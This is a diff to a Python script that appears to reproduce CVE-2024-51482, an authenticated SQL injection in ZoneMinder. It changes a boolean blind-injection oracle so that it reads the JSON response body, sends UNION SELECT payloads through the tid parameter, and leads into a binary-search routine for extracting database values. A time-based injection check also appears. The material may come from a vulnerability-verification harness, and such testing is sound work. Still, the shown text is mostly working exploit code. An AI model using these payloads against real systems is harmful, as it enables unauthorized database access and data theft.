@@ -84,7 +84,7 @@ def main() -> None:
 
     assert_orphan_flag_not_exposed(session)
 
-    def status_for_tid(tid: str) -> int:
+    def response_for_tid(tid: str) -> tuple[int, bytes]:
         query = urlencode([
             ("view", "request"),
             ("request", "event"),
@@ -95,11 +95,13 @@ def main() -> None:
         request = Request(f"{BASE}/zm/index.php?{query}", headers=HEADERS, method="GET")
         try:
             with session.open(request, timeout=12) as response:
-                response.read()
-                return response.status
+                return response.status, response.read()
         except urllib.error.HTTPError as error:
-            error.read()
-            return error.code
+            return error.code, error.read()
+
+    def status_for_tid(tid: str) -> int:
+        status, _ = response_for_tid(tid)
+        return status
 
     def timed_probe(tid: str) -> tuple[int, float]:
         started = time.monotonic()
@@ -121,15 +123,36 @@ def main() -> None:
     print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
 
     def boolean_status(condition: str) -> int:
-        # TagId=0 avoids rows in the real Events_Tags fixture. The true UNION
-        # branch returns a row; the false branch reaches ZoneMinder's error path.
-        return status_for_tid(f"0 UNION SELECT 1,2,3,4 WHERE ({condition})")
+        # TagId=0 avoids rows in the real Events_Tags fixture. Both branches
+        # return HTTP 200: true yields {"result":"Ok"}, while false reaches
+        # the bound DELETE path and yields {"result":"Ok","response":0}.
+        status, body = response_for_tid(
+            f"0 UNION SELECT 1,2,3,4 WHERE ({condition})"
+        )
+        if status != 200:
+            raise SystemExit(
+                f"ZoneMinder boolean oracle returned HTTP {status}: "
+                f"{body[:300].decode('utf-8', 'replace')!r}"
+            )
+        try:
+            payload = json.loads(body.decode("utf-8"))
+        except (UnicodeDecodeError, json.JSONDecodeError) as error:
+            raise SystemExit(
+                f"ZoneMinder boolean oracle returned invalid JSON: {error}"
+            ) from error
+        if payload.get("result") != "Ok":
+            raise SystemExit(f"ZoneMinder boolean oracle returned unexpected JSON: {payload!r}")
+        if "response" not in payload:
+            return 1
+        if payload.get("response") == 0:
+            return 0
+        raise SystemExit(f"ZoneMinder boolean oracle returned unexpected response: {payload!r}")
 
     true_status = boolean_status("1=1")
     false_status = boolean_status("1=2")
-    if true_status != 200 or false_status != 500:
+    if true_status != 1 or false_status != 0:
         raise SystemExit(
-            f"ZoneMinder boolean oracle mismatch: true={true_status}, false={false_status}"
+            f"ZoneMinder JSON boolean oracle mismatch: true={true_status}, false={false_status}"
         )
     def extract_sql_value(expression: str, max_length: int = 128) -> str:
         low, high = 1, max_length
